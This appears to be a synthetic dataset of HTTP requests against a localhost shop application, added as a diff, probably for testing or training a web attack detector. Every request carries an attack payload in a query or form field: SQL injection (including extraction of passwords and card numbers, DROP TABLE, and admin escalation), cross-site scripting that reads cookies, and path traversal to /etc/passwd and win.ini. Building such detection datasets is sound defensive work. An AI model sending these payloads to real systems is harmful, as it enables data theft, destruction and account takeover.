@@ -1,0 +1,616 @@
+GET http://localhost:8080/shop/view.jsp?item=1%27%20OR%20%271%27%3D%271 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 42
+
+text=1%27%20OR%20%271%27%3D%271&pwd=x1y2z3
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 43
+
+login=1%27%20OR%20%271%27%3D%271&pwd=x1y2z3
+
+GET http://localhost:8080/shop/search.jsp?q=%27%20OR%201%3D1--%20 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 37
+
+text=%27%20OR%201%3D1--%20&pwd=x1y2z3
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 37
+
+name=%27%20OR%201%3D1--%20&pwd=x1y2z3
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 29
+
+name=admin%27--%20&pwd=x1y2z3
+
+GET http://localhost:8080/shop/view.jsp?item=admin%27--%20 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 30
+
+login=admin%27--%20&pwd=x1y2z3
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 30
+
+name=1%20OR%201%3D1&pwd=x1y2z3
+
+GET http://localhost:8080/shop/view.jsp?item=1%20OR%201%3D1 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 31
+
+login=1%20OR%201%3D1&pwd=x1y2z3
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 41
+
+text=%27%20OR%20%27a%27%3D%27a&pwd=x1y2z3
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 42
+
+login=%27%20OR%20%27a%27%3D%27a&pwd=x1y2z3
+
+GET http://localhost:8080/shop/products.jsp?id=%27%20OR%20%27a%27%3D%27a HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/search.jsp?q=x%27%20OR%20%271%27%3D%271%27%20--%20 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 53
+
+name=x%27%20OR%20%271%27%3D%271%27%20--%20&pwd=x1y2z3
+
+GET http://localhost:8080/shop/products.jsp?id=x%27%20OR%20%271%27%3D%271%27%20--%20 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/view.jsp?item=1%29%20OR%20%281%3D1 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/products.jsp?id=1%29%20OR%20%281%3D1 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/search.jsp?q=1%29%20OR%20%281%3D1 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 39
+
+text=%27%20OR%20%27%27%3D%27&pwd=x1y2z3
+
+GET http://localhost:8080/shop/search.jsp?q=%27%20OR%20%27%27%3D%27 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/products.jsp?id=%27%20OR%20%27%27%3D%27 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/products.jsp?id=1%20UNION%20SELECT%20username%2Cpassword%20FROM%20users HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 71
+
+name=1%20UNION%20SELECT%20username%2Cpassword%20FROM%20users&pwd=x1y2z3
+
+GET http://localhost:8080/shop/search.jsp?q=1%20UNION%20SELECT%20username%2Cpassword%20FROM%20users HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/products.jsp?id=-1%27%20UNION%20SELECT%201%2C2%2C3--%20 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 55
+
+name=-1%27%20UNION%20SELECT%201%2C2%2C3--%20&pwd=x1y2z3
+
+GET http://localhost:8080/shop/view.jsp?item=-1%27%20UNION%20SELECT%201%2C2%2C3--%20 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/products.jsp?id=1%20UNION%20ALL%20SELECT%20NULL%2CNULL HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 54
+
+text=1%20UNION%20ALL%20SELECT%20NULL%2CNULL&pwd=x1y2z3
+
+GET http://localhost:8080/shop/search.jsp?q=1%20UNION%20ALL%20SELECT%20NULL%2CNULL HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/view.jsp?item=%27%20UNION%20SELECT%20card%2Ccvv%20FROM%20payments--%20 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 73
+
+login=%27%20UNION%20SELECT%20card%2Ccvv%20FROM%20payments--%20&pwd=x1y2z3
+
+GET http://localhost:8080/shop/search.jsp?q=%27%20UNION%20SELECT%20card%2Ccvv%20FROM%20payments--%20 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 82
+
+text=1%20UNION%20SELECT%20table_name%20FROM%20information_schema.tables&pwd=x1y2z3
+
+GET http://localhost:8080/shop/search.jsp?q=1%20UNION%20SELECT%20table_name%20FROM%20information_schema.tables HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 83
+
+login=1%20UNION%20SELECT%20table_name%20FROM%20information_schema.tables&pwd=x1y2z3
+
+GET http://localhost:8080/shop/search.jsp?q=1%3B%20DROP%20TABLE%20users HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 44
+
+login=1%3B%20DROP%20TABLE%20users&pwd=x1y2z3
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 43
+
+text=1%3B%20DROP%20TABLE%20users&pwd=x1y2z3
+
+GET http://localhost:8080/shop/search.jsp?q=1%27%3B%20DELETE%20FROM%20users%20WHERE%20%271%27%3D%271 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/products.jsp?id=1%27%3B%20DELETE%20FROM%20users%20WHERE%20%271%27%3D%271 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 72
+
+text=1%27%3B%20DELETE%20FROM%20users%20WHERE%20%271%27%3D%271&pwd=x1y2z3
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 53
+
+name=1%3BINSERT%20INTO%20t%20VALUES%281%29&pwd=x1y2z3
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 54
+
+login=1%3BINSERT%20INTO%20t%20VALUES%281%29&pwd=x1y2z3
+
+GET http://localhost:8080/shop/view.jsp?item=1%3BINSERT%20INTO%20t%20VALUES%281%29 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 56
+
+login=1%3B%20UPDATE%20users%20SET%20admin%3D1&pwd=x1y2z3
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 55
+
+name=1%3B%20UPDATE%20users%20SET%20admin%3D1&pwd=x1y2z3
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 55
+
+text=1%3B%20UPDATE%20users%20SET%20admin%3D1&pwd=x1y2z3
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 69
+
+name=1%2F%2A%2A%2FUnIoN%2F%2A%2A%2FSeLeCt%2F%2A%2A%2F1%2C2&pwd=x1y2z3
+
+GET http://localhost:8080/shop/products.jsp?id=1%2F%2A%2A%2FUnIoN%2F%2A%2A%2FSeLeCt%2F%2A%2A%2F1%2C2 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 69
+
+text=1%2F%2A%2A%2FUnIoN%2F%2A%2A%2FSeLeCt%2F%2A%2A%2F1%2C2&pwd=x1y2z3
+
+GET http://localhost:8080/shop/products.jsp?id=1%09OR%091%3D1 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 31
+
+login=1%09OR%091%3D1&pwd=x1y2z3
+
+GET http://localhost:8080/shop/view.jsp?item=1%09OR%091%3D1 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/products.jsp?id=1%27%20oR%2F%2A%2A%2F1%3D1%23 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/search.jsp?q=1%27%20oR%2F%2A%2A%2F1%3D1%23 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 45
+
+text=1%27%20oR%2F%2A%2A%2F1%3D1%23&pwd=x1y2z3
+
+GET http://localhost:8080/shop/search.jsp?q=1%20UNION%0ASELECT%201 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 38
+
+text=1%20UNION%0ASELECT%201&pwd=x1y2z3
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 39
+
+login=1%20UNION%0ASELECT%201&pwd=x1y2z3
+
+GET http://localhost:8080/shop/search.jsp?q=1%2F%2A%2A%2FOR%2F%2A%2A%2F2%3E1 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 49
+
+login=1%2F%2A%2A%2FOR%2F%2A%2A%2F2%3E1&pwd=x1y2z3
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 48
+
+name=1%2F%2A%2A%2FOR%2F%2A%2A%2F2%3E1&pwd=x1y2z3
+
+GET http://localhost:8080/shop/view.jsp?item=%27%2F%2A%2A%2FoR%2F%2A%2A%2F%27a%27%3D%27a HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 60
+
+login=%27%2F%2A%2A%2FoR%2F%2A%2A%2F%27a%27%3D%27a&pwd=x1y2z3
+
+GET http://localhost:8080/shop/search.jsp?q=%27%2F%2A%2A%2FoR%2F%2A%2A%2F%27a%27%3D%27a HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/products.jsp?id=1%20uNiOn%20aLl%20sElEcT%201%2C2%2C3 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 53
+
+login=1%20uNiOn%20aLl%20sElEcT%201%2C2%2C3&pwd=x1y2z3
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 52
+
+name=1%20uNiOn%20aLl%20sElEcT%201%2C2%2C3&pwd=x1y2z3
+
+GET http://localhost:8080/shop/products.jsp?id=%3Cscript%3Ealert%281%29%3C%2Fscript%3E HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 55
+
+text=%3Cscript%3Ealert%281%29%3C%2Fscript%3E&pwd=x1y2z3
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 55
+
+name=%3Cscript%3Ealert%281%29%3C%2Fscript%3E&pwd=x1y2z3
+
+GET http://localhost:8080/shop/products.jsp?id=%3Cimg%20src%3Dx%20onerror%3Dalert%281%29%3E HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/search.jsp?q=%3Cimg%20src%3Dx%20onerror%3Dalert%281%29%3E HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 60
+
+text=%3Cimg%20src%3Dx%20onerror%3Dalert%281%29%3E&pwd=x1y2z3
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 56
+
+login=%22%3E%3Csvg%2Fonload%3Dalert%281%29%3E&pwd=x1y2z3
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 55
+
+name=%22%3E%3Csvg%2Fonload%3Dalert%281%29%3E&pwd=x1y2z3
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 55
+
+text=%22%3E%3Csvg%2Fonload%3Dalert%281%29%3E&pwd=x1y2z3
+
+GET http://localhost:8080/shop/search.jsp?q=%3CScRiPt%3Ealert%28document.cookie%29%3C%2FScRiPt%3E HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 70
+
+login=%3CScRiPt%3Ealert%28document.cookie%29%3C%2FScRiPt%3E&pwd=x1y2z3
+
+GET http://localhost:8080/shop/products.jsp?id=%3CScRiPt%3Ealert%28document.cookie%29%3C%2FScRiPt%3E HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/search.jsp?q=%3Cbody%20onload%3Dalert%281%29%3E HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 51
+
+login=%3Cbody%20onload%3Dalert%281%29%3E&pwd=x1y2z3
+
+GET http://localhost:8080/shop/products.jsp?id=%3Cbody%20onload%3Dalert%281%29%3E HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 42
+
+login=javascript%3Aalert%281%29&pwd=x1y2z3
+
+GET http://localhost:8080/shop/view.jsp?item=javascript%3Aalert%281%29 HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 41
+
+name=javascript%3Aalert%281%29&pwd=x1y2z3
+
+GET http://localhost:8080/shop/view.jsp?item=..%2F..%2F..%2F..%2Fetc%2Fpasswd HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/login.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 49
+
+login=..%2F..%2F..%2F..%2Fetc%2Fpasswd&pwd=x1y2z3
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 48
+
+text=..%2F..%2F..%2F..%2Fetc%2Fpasswd&pwd=x1y2z3
+
+GET http://localhost:8080/shop/search.jsp?q=..%2f..%2fetc%2fpasswd HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 38
+
+name=..%2f..%2fetc%2fpasswd&pwd=x1y2z3
+
+GET http://localhost:8080/shop/view.jsp?item=..%2f..%2fetc%2fpasswd HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/search.jsp?q=....%2F%2F....%2F%2Fetc%2Fpasswd HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/products.jsp?id=....%2F%2F....%2F%2Fetc%2Fpasswd HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+POST http://localhost:8080/shop/comment.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 48
+
+text=....%2F%2F....%2F%2Fetc%2Fpasswd&pwd=x1y2z3
+
+POST http://localhost:8080/shop/register.jsp HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 48
+
+name=..%2F..%2F..%2Fwindows%2Fwin.ini&pwd=x1y2z3
+
+GET http://localhost:8080/shop/view.jsp?item=..%2F..%2F..%2Fwindows%2Fwin.ini HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
+GET http://localhost:8080/shop/products.jsp?id=..%2F..%2F..%2Fwindows%2Fwin.ini HTTP/1.1
+Host: localhost:8080
+User-Agent: Mozilla/5.0 (synthetic)
+
